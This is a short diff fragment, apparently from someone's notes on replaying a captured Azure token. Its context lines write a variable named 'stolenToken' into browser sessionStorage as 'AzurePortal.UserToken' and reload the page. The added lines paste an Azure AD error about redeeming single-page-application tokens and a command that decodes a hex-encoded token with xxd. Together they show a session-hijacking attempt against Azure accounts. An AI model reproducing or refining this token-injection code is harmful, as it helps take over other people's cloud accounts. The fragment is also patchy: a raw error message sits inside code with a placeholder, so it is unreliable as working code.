@@ -86,4 +86,7 @@ window.sessionStorage.setItem("AzurePortal.UserToken", stolenToken);
 // This forces the browser to refresh and check its storage
 window.location.reload();
 
+
+Error : "error":"invalid_request","error_description":"AADSTS9002327: Tokens issued for the 'Single-Page Application' client-type may only be redeemed via cross-origin requests. Trace ID: 3fd509c6-8010-4a52-a3a1-56a3a9770f00 Correlation ID: 6a46f12c-2383-4a72-ac40-67dbc9c4bd02 Timestamp: 2026-03-20 16:28:07Z","error_codes":[9002327],"timestamp":"2026-03-20 16:28:07Z","trace_id":"3fd509c6-8010-4a52-a3a1-56a3a9770f00","correlation_id":"6a46f12c-2383-4a72-ac40-67dbc9c4bd02"}  
+
 echo "65794A...[PASTE_FULL_HEX_STRING]" | xxd -r -p
